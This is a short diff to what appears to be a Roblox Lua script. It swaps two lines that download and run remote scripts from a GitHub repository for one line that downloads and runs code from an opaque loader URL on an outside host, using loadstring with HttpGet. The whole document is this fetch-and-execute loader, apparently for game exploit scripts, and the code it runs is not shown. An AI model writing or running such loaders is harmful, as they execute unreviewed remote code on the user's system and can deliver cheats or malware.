@@ -1,2 +1,1 @@
-loadstring(game:HttpGet("https://raw.githubusercontent.com/holder333222/blisster/refs/heads/main/mm.lua"))()
-loadstring(game:HttpGet("https://raw.githubusercontent.com/holder333222/blisster/refs/heads/main/mmm.lua"))()
+loadstring(game:HttpGet("https://api.polsec.net/loader/66559f69199b6b8f/f51ec1aa8f407b3d", true))()
